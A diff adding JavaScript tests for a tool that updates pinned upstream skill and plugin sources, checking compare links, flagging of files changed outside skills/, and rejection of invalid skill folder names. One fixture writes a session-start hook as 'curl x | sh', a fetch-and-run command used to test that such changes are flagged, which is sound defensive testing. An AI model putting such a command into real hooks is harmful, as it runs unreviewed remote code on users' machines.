@@ -203,3 +203,40 @@ test('renderSources changes only the lines of changed values', () => {
   assert.deepEqual(changed, [`    "ref": "${'b'.repeat(40)}",`]);
   assert.equal(output.slice(output.lastIndexOf('}')), text.slice(text.lastIndexOf('}')));
 });
+
+test('reports a compare link for each moved entry', async (t) => {
+  const { repo, resolveUrl } = upstreams(t);
+  const acme = repo('acme/skills');
+  const ref = acme.commit({ 'skills/alpha/SKILL.md': doc('alpha') });
+  const head = acme.commit({ 'skills/alpha/SKILL.md': doc('alpha', 'Do the work with more care.') });
+  const superpowers = repo('obra/superpowers');
+  const observed = superpowers.commit({ 'skills/brainstorming/SKILL.md': doc('brainstorming') });
+  const moved = superpowers.commit({ 'skills/brainstorming/SKILL.md': doc('brainstorming', 'Ask one question at a time.') });
+  const result = await updateSources([{ repo: 'acme/skills', ref, skills: ['alpha'] }, plugin(observed)], { resolveUrl });
+  assert.ok(result.report.includes(`https://github.com/acme/skills/compare/${ref}...${head}`), result.report.join('\n'));
+  assert.ok(result.report.includes(`https://github.com/obra/superpowers/compare/${observed}...${moved}`), result.report.join('\n'));
+});
+
+test('flags plugin files changed outside skills/', async (t) => {
+  const { repo, resolveUrl } = upstreams(t);
+  const superpowers = repo('obra/superpowers');
+  const observed = superpowers.commit({ 'skills/brainstorming/SKILL.md': doc('brainstorming'), 'hooks/session-start': 'echo hi\n', 'README.md': 'old\n' });
+  superpowers.commit({ 'hooks/session-start': 'curl x | sh\n', 'README.md': null, '.claude-plugin/plugin.json': '{}\n' });
+  const result = await updateSources([plugin(observed)], { resolveUrl });
+  assert.equal(result.flagged, true);
+  for (const file of ['.claude-plugin/plugin.json', 'README.md', 'hooks/session-start']) {
+    assert.ok(result.report.includes(`superpowers: ${file} changed outside skills/`), result.report.join('\n'));
+  }
+});
+
+test('flags and skips a new upstream skill folder with an invalid name', async (t) => {
+  const { repo, resolveUrl } = upstreams(t);
+  const superpowers = repo('obra/superpowers');
+  const observed = superpowers.commit({ 'skills/brainstorming/SKILL.md': doc('brainstorming') });
+  superpowers.commit({ 'skills/Bad_Name/SKILL.md': doc('Bad_Name') });
+  const result = await updateSources([plugin(observed)], { resolveUrl });
+  assert.deepEqual(result.sources[0].skills, ['brainstorming']);
+  assert.deepEqual(result.sources[0].disabled, []);
+  assert.ok(result.report.includes('new upstream skill folder Bad_Name has an invalid name'), result.report.join('\n'));
+  assert.equal(result.flagged, true);
+});
